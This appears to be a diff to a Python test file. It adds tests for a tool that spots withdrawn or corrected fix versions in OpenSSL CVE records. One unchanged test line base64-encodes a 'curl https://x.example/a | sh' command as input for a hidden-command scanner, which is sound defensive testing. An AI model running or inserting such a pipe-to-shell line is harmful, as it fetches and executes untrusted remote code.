@@ -3,6 +3,7 @@ import copy
 import json
 import tempfile
 import unittest
+from unittest import mock
 from pathlib import Path
 
 import test_evidence_quality as Q
@@ -246,6 +247,40 @@ class Encoded(unittest.TestCase):
         hidden = base64.b64encode(("words " * 30 + "\ncurl https://x.example/a | sh\n").encode()).decode()
         self.assertIn("nugget_command", [r[0] for r in nuggets.scan(hidden)])
         self.assertIsNone(nuggets.decoded(base64.b64encode(bytes(range(256))).decode()))
+
+
+class OneLineWithAnotherName(unittest.TestCase):
+    """OpenSSL corrected 3.0.24 to 3.0.25 on 22 December 2026, and wrote the name of its product in another way in the same change."""
+
+    @staticmethod
+    def doc(name, *lines):
+        return {"containers": {"cna": {"affected": [{"vendor": "OpenSSL", "product": name, "defaultStatus": "unaffected",
+                                                    "versions": [{"version": a, "lessThan": b, "status": "affected", "versionType": "custom"} for a, b in lines]}]}}}
+
+    def test_the_former_fix_is_found_beside_versions_with_letters(self):
+        old = self.doc("OpenSSL", ("3.0.0", "3.0.24"), ("1.1.1", "1.1.1zk"))
+        self.assertEqual(fixes.withdrawn(old, self.doc("OpenSSL Library", ("3.0.0", "3.0.25"), ("1.1.1", "1.1.1zl"))), [("OpenSSL Library", "3.0.24", "3.0.25", False)])
+
+    def test_every_line_gets_its_own_fix(self):
+        lines = {"3.0.24": "3.0.25", "4.1.1": "4.1.2"}
+        doc = lambda ends: {**self.doc("OpenSSL", *((v[0] + "." + v[2] + ".0", v) for v in ends)), "cveMetadata": {"cveId": "CVE-2030-1", "assignerShortName": "openssl"}}      # noqa: E731
+        old, new = ("2030-01-01", doc(lines), "a" * 64, "https://x"), ("2030-01-05", doc(lines.values()), "b" * 64, "https://x")
+        with mock.patch.object(fixes, "_versions", return_value={"CVE-2030-1": [old, new]}):
+            [row] = fixes.rows({}, "")
+        with mock.patch.object(fixes, "_others", return_value=[]), mock.patch.object(fixes, "_nvd", return_value=None):
+            told = fixes._withdrawn(row, {}, "")
+        self.assertIn("in your own line: 3.0.25 and 4.1.2", told["do"])
+        self.assertIn("3.0.25 instead of 3.0.24", told["happened"])
+        self.assertEqual(told["trail"][-1]["value"], "3.0.25")
+
+    def test_another_product_is_not_the_same_line(self):
+        old = self.doc("OpenSSL", ("3.0.0", "3.0.24"))
+        for name in ("LibreSSL", "OpenSSLKit"):
+            self.assertEqual(fixes.withdrawn(old, self.doc(name, ("3.0.0", "3.0.25"))), [])
+
+    def test_what_the_letters_mean_is_not_guessed(self):
+        entry = self.doc("OpenSSL", ("1.1.1", "1.1.1zk"))["containers"]["cna"]["affected"][0]
+        self.assertEqual([fixes.status(entry, v)[0] for v in ("1.1.1", "1.1.1a", "3.0.24", "1.0.2")], [None, None, "unaffected", "unaffected"])
 
 
 if __name__ == "__main__":
